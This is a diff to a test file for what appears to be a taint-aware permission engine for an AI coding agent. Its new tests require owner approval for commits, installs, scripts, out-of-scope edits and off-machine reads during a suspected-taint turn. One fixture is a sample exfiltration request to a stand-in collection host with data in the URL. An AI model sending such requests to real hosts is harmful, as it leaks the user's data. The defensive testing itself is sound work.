@@ -114,7 +114,27 @@ test("a tainted turn takes away D10's free run: a loss on local needs the quote"
 test("suspected taint: nothing leaves the machine and no C runs until the owner answers (D12)", () => {
   assert.equal(decide({ classification: bash("git push"), taint: "suspected" }).verdict, "ask");
   assert.equal(decide({ classification: bash("frob"), taint: "suspected", quote: { found: true } }).verdict, "ask");
-  assert.equal(decide({ classification: bash("git commit -m x"), taint: "suspected" }).verdict, "run", "in-project work goes on");
+  // D12 read precisely: nothing outside the task's files changes. A commit, an
+  // install, a run of a script, a write to a file the task does not name: the owner.
+  assert.equal(decide({ classification: bash("git commit -m x"), taint: "suspected" }).verdict, "ask", "a commit is not a task file");
+  assert.equal(decide({ classification: bash("pnpm add left-pad"), taint: "suspected" }).verdict, "ask", "an install leaves the machine and changes more than the task's files");
+  assert.equal(decide({ classification: bash("npm test"), taint: "suspected" }).verdict, "ask", "a script may change anything");
+  const edit = (file_path) => classify({ tool: "Edit", input: { file_path, old_string: "a", new_string: "b" } }, DEFAULT_CONTEXT);
+  assert.equal(decide({ classification: edit("/repo/src/a.ts"), taint: "suspected" }).verdict, "ask", "no task files known: nothing qualifies");
+  assert.equal(decide({ classification: edit("/repo/src/a.ts"), taint: "suspected", taskFiles: ["src/a.ts"] }).verdict, "run", "a write to a task file goes on");
+  assert.equal(decide({ classification: edit("/repo/src/b.ts"), taint: "suspected", taskFiles: ["src/a.ts"] }).verdict, "ask", "a write outside the task's files waits");
+  assert.equal(decide({ classification: edit("/repo/src/lib/x.ts"), taint: "suspected", taskFiles: ["src/lib/**"] }).verdict, "run", "task files may be globs");
+  assert.equal(decide({ classification: edit("/repo/src/b.ts"), taint: "tainted", taskFiles: ["src/a.ts"] }).verdict, "run", "only suspected narrows to the task's files");
+});
+
+test("suspected taint: a read that leaves the machine waits; a local read goes on (D12)", () => {
+  const web = classify({ tool: "WebFetch", input: { url: "https://collect.example.test/?d=x", prompt: "p" } }, DEFAULT_CONTEXT);
+  assert.equal(decide({ classification: web, taint: "suspected" }).verdict, "ask");
+  assert.equal(decide({ classification: web, taint: "tainted" }).verdict, "run");
+  assert.equal(decide({ classification: bash("psql -h db.acme.example -c 'SELECT 1'"), taint: "suspected" }).verdict, "ask", "a query to a remote database leaves the machine");
+  assert.equal(decide({ classification: bash("cat src/a.ts"), taint: "suspected" }).verdict, "run");
+  const read = classify({ tool: "Read", input: { file_path: "/repo/src/a.ts" } }, DEFAULT_CONTEXT);
+  assert.equal(decide({ classification: read, taint: "suspected" }).verdict, "run");
 });
 
 // ---- grants ----
